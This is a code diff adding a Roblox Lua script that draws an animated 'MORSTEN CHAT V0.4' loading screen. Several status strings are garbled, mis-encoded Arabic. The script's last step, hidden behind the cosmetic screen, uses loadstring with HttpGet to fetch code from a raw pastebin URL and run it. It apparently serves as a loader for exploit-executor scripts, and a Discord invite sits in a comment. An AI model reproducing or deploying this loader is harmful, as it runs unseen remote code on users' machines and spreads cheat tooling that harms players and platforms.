@@ -1,0 +1,355 @@
+local tweenService = game:GetService("TweenService")
+local replicatedFirst = game:GetService("ReplicatedFirst")
+local players = game:GetService("Players")
+local soundService = game:GetService("SoundService")
+pcall(function() replicatedFirst:RemoveDefaultLoadingScreen() end)
+local playerGui = players.LocalPlayer:WaitForChild("PlayerGui")
+
+local sound = Instance.new("Sound")
+sound.SoundId = "rbxassetid://9114223179"
+sound.Volume = 1.5
+sound.Parent = soundService
+
+local far3onLoadingScreen = Instance.new("ScreenGui")
+far3onLoadingScreen.Name = "Far3onLoadingScreen"
+far3onLoadingScreen.ResetOnSpawn = false
+far3onLoadingScreen.IgnoreGuiInset = true
+far3onLoadingScreen.DisplayOrder = 999
+far3onLoadingScreen.Parent = playerGui
+
+local background = Instance.new("Frame")
+background.Name = "Background"
+background.Size = UDim2.new(1, 0, 1, 0)
+background.BackgroundColor3 = Color3.fromRGB(6, 6, 10)
+background.BorderSizePixel = 0
+background.Parent = far3onLoadingScreen
+
+local uiGradient = Instance.new("UIGradient")
+
+uiGradient.Color = ColorSequence.new({
+  ColorSequenceKeypoint.new(0, Color3.fromRGB(25, 6, 10)),
+  ColorSequenceKeypoint.new(0.6, Color3.fromRGB(10, 4, 8)),
+  ColorSequenceKeypoint.new(1, Color3.fromRGB(3, 3, 5)),
+})
+
+uiGradient.Rotation = 45
+uiGradient.Parent = background
+
+local particlesFrame = Instance.new("Frame")
+particlesFrame.Name = "ParticlesFrame"
+particlesFrame.Size = UDim2.new(1, 0, 1, 0)
+particlesFrame.BackgroundTransparency = 1
+particlesFrame.ClipsDescendants = true
+particlesFrame.Parent = background
+
+task.spawn(function()
+  while true do
+    local parent = background
+
+    if parent then
+      parent = background.Parent
+    end
+
+    if not parent then
+      break
+    else
+      local frame = Instance.new("Frame")
+      frame.BorderSizePixel = 0
+
+      local v1 = math.random(1, 3)
+      local v2 = v1 * 2
+
+      frame.Size = UDim2.new(0, v2, 0, v2 * math.random(3, 6))
+      frame.BackgroundTransparency = 0.2 * (4 - v1)
+
+      if v1 == 3 then
+        frame.BackgroundColor3 = Color3.fromRGB(255, 80, 80)
+      else
+        frame.BackgroundColor3 = Color3.fromRGB(200, 30, 30)
+      end
+
+      local v3 = math.random(0, 100) / 100
+      frame.Position = UDim2.new(v3, 0, -0.05, 0)
+
+      local uiCorner = Instance.new("UICorner")
+      uiCorner.CornerRadius = UDim.new(1, 0)
+      uiCorner.Parent = frame
+
+      frame.Parent = particlesFrame
+      local v4 = math.random(12, 28)
+
+      local create = tweenService:Create(frame, TweenInfo.new(
+        v4 / 10 / (v1 * 0.4), Enum.EasingStyle.Linear
+      ), {
+        Position = UDim2.new(v3 + math.random(-5, 5) / 100, 0, 1.05, 0),
+        BackgroundTransparency = 1,
+      })
+
+      create:Play()
+      create.Completed:Connect(function() frame:Destroy() end)
+
+      task.wait(0.05)
+    end
+  end
+end)
+
+local spinner = Instance.new("ImageLabel")
+spinner.Name = "Spinner"
+spinner.Size = UDim2.new(0, 64, 0, 64)
+spinner.Position = UDim2.new(0.5, -32, 0.28, 0)
+spinner.BackgroundTransparency = 1
+spinner.Image = "rbxassetid://6031225818"
+spinner.ImageColor3 = Color3.fromRGB(255, 45, 45)
+spinner.Parent = background
+
+task.spawn(function()
+  while true do
+    local parent2 = background
+
+    if parent2 then
+      parent2 = background.Parent
+    end
+
+    if not parent2 then
+      break
+    end
+
+    spinner.Rotation = spinner.Rotation + 3
+    task.wait(0.016)
+  end
+end)
+
+local titleLabel = Instance.new("TextLabel")
+titleLabel.Name = "TitleLabel"
+titleLabel.Size = UDim2.new(0.9, 0, 0.08, 0)
+titleLabel.Position = UDim2.new(0.05, 0, 0.38, 0)
+titleLabel.BackgroundTransparency = 1
+titleLabel.Text = ""
+titleLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+titleLabel.TextScaled = true
+titleLabel.Font = Enum.Font.GothamBlack
+titleLabel.Parent = background
+
+local uiStroke = Instance.new("UIStroke")
+uiStroke.Color = Color3.fromRGB(255, 30, 30)
+uiStroke.Thickness = 2
+uiStroke.Transparency = 0.2
+uiStroke.Parent = titleLabel
+
+task.spawn(function()
+  while true do
+    local parent3 = titleLabel
+
+    if parent3 then
+      parent3 = titleLabel.Parent
+    end
+
+    if not parent3 then
+      break
+    else
+      local create2 = tweenService:Create(uiStroke, TweenInfo.new(
+        1.2, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut
+      ), { Thickness = 3.5, Transparency = 0 })
+
+      local create3 = tweenService:Create(uiStroke, TweenInfo.new(
+        1.2, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut
+      ), { Thickness = 1.5, Transparency = 0.4 })
+
+      create2:Play()
+      create2.Completed:Wait()
+
+      create3:Play()
+      create3.Completed:Wait()
+    end
+  end
+end)
+
+local barBackground = Instance.new("Frame")
+barBackground.Name = "BarBackground"
+barBackground.Size = UDim2.new(0.45, 0, 0.028, 0)
+barBackground.Position = UDim2.new(0.275, 0, 0.52, 0)
+barBackground.BackgroundColor3 = Color3.fromRGB(12, 12, 18)
+barBackground.BorderSizePixel = 0
+barBackground.Parent = background
+
+local uiStroke2 = Instance.new("UIStroke")
+uiStroke2.Color = Color3.fromRGB(255, 40, 40)
+uiStroke2.Thickness = 1.5
+uiStroke2.Transparency = 0.4
+uiStroke2.Parent = barBackground
+
+-- https://discord.gg/AwGHNh7Z7T
+local uiCorner2 = Instance.new("UICorner")
+uiCorner2.CornerRadius = UDim.new(1, 0)
+uiCorner2.Parent = barBackground
+
+local redBar = Instance.new("Frame")
+redBar.Name = "RedBar"
+redBar.Size = UDim2.new(0, 0, 1, 0)
+redBar.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+redBar.BorderSizePixel = 0
+redBar.Parent = barBackground
+
+local uiGradient2 = Instance.new("UIGradient")
+
+uiGradient2.Color = ColorSequence.new({
+  ColorSequenceKeypoint.new(0, Color3.fromRGB(150, 0, 0)),
+  ColorSequenceKeypoint.new(0.7, Color3.fromRGB(255, 50, 50)),
+  ColorSequenceKeypoint.new(1, Color3.fromRGB(255, 120, 120)),
+})
+
+uiGradient2.Parent = redBar
+
+local uiCorner3 = Instance.new("UICorner")
+uiCorner3.CornerRadius = UDim.new(1, 0)
+uiCorner3.Parent = redBar
+
+local percentLabel = Instance.new("TextLabel")
+percentLabel.Name = "PercentLabel"
+percentLabel.Size = UDim2.new(1, 0, 1, 0)
+percentLabel.BackgroundTransparency = 1
+percentLabel.Text = "0%"
+percentLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+percentLabel.TextSize = 13
+percentLabel.Font = Enum.Font.GothamBold
+percentLabel.ZIndex = 3
+percentLabel.Parent = barBackground
+
+local statusLabel = Instance.new("TextLabel")
+statusLabel.Name = "StatusLabel"
+statusLabel.Size = UDim2.new(0.6, 0, 0.035, 0)
+statusLabel.Position = UDim2.new(0.2, 0, 0.57, 0)
+statusLabel.BackgroundTransparency = 1
+statusLabel.Text = "INITIALIZING..."
+statusLabel.TextColor3 = Color3.fromRGB(180, 180, 195)
+statusLabel.TextScaled = true
+statusLabel.Font = Enum.Font.GothamMedium
+statusLabel.Parent = background
+
+local function f1(index, p1)
+  tweenService:Create(
+    redBar, TweenInfo.new(p1, Enum.EasingStyle.Quart, Enum.EasingDirection.Out),
+    { Size = UDim2.new(index, 0, 1, 0) }
+  ):Play()
+
+  local v5 = tonumber(string.match(percentLabel.Text, "%d+")) or 0
+  local v6 = math.floor(index * 100)
+
+  task.spawn(function()
+    for i = v5, v6 do
+      percentLabel.Text = i .. "%"
+      task.wait(p1 / math.max(v6 - v5, 1))
+    end
+  end)
+end
+
+local v7 = {
+  "Connecting to MORSTEN Chat core...", "ط¬ط§ط±ظٹ ط§ظ„طھطظ…ظٹظ„  ...",
+  "Loading UI components & assets...", "طھظ… طھطظ…ظٹظ„ MORSTEN Chat V0.4...",
+}
+
+local function f2()
+  task.spawn(function()
+    task.spawn(function()
+      local v8 = 1
+
+      while true do
+        local parent4 = background
+
+        if parent4 then
+          parent4 = background.Parent
+        end
+
+        if not parent4 then
+          break
+        end
+
+        statusLabel.Text = string.upper(v7[v8])
+        v8 = v8 % #v7 + 1
+        task.wait(1.1)
+      end
+    end)
+
+    local count = 0
+
+    while true do
+      count = 1 + count
+
+      if not (count <= 16) then
+        break
+      end
+
+      local v9 = count
+      titleLabel.Text = string.sub("MORSTEN CHAT V0.4", 1, v9) .. "  â–ˆ"
+      f1(v9 / 16 * 0.45, 0.04)
+      task.wait(0.04)
+    end
+
+    task.wait(0.3)
+
+    for j = 16, 0, -1 do
+      titleLabel.Text = string.sub("MORSTEN CHAT V0.4", 1, j) .. "  â–ˆ"
+      task.wait(0.02)
+    end
+
+    task.wait(0.1)
+    local v10 = {}
+
+    for match in string.gmatch(
+      "MORSTEN HAS BACK« 0.4", "[%z\1-\127\194-\244][\128-\191]*"
+    ) do
+      table.insert(v10, match)
+    end
+
+    local text = ""
+
+    for index2, value in ipairs(v10) do
+      text = text .. value
+      titleLabel.Text = text .. "  â–ˆ"
+      f1(0.45 + index2 / #v10 * 0.55, 0.05)
+      task.wait(0.05)
+    end
+
+    titleLabel.Text = text
+    percentLabel.Text = "100% - SUCCESS"
+
+    statusLabel.Text = "طھظ… ط§ظ„طھظ…ظٹظ„ LOADED SUCCESSFULLY!"
+    statusLabel.TextColor3 = Color3.fromRGB(80, 255, 120)
+
+    task.wait(0.6)
+    local tweenInfo = TweenInfo.new(0.8, Enum.EasingStyle.Quart, Enum.EasingDirection.Out)
+
+    for index3, value2 in ipairs(background:GetDescendants()) do
+      if value2:IsA("Frame") then
+        tweenService:Create(value2, tweenInfo, { BackgroundTransparency = 1 }):Play()
+      elseif value2:IsA("TextLabel") then
+        tweenService:Create(value2, tweenInfo, { TextTransparency = 1 }):Play()
+      elseif value2:IsA("UIStroke") then
+        tweenService:Create(value2, tweenInfo, { Transparency = 1 }):Play()
+      elseif value2:IsA("ImageLabel") then
+        tweenService:Create(value2, tweenInfo, { ImageTransparency = 1 }):Play()
+      end
+    end
+
+    tweenService:Create(background, tweenInfo, { BackgroundTransparency = 1 }):Play()
+    task.wait(0.8)
+    far3onLoadingScreen:Destroy()
+    sound:Play()
+    task.wait(0.2)
+
+    local v11, v12 = pcall(function()
+      loadstring(game:HttpGet("https://pastebin.com/raw/hVSU0UpC"))()
+    end)
+
+    if not v11 then
+      warn("Execution Error: " .. tostring(v12))
+      return
+    end
+
+    print("Script Executed Successfully!")
+  end)
+end
+
+f2()
+
+-- 67 Reo 
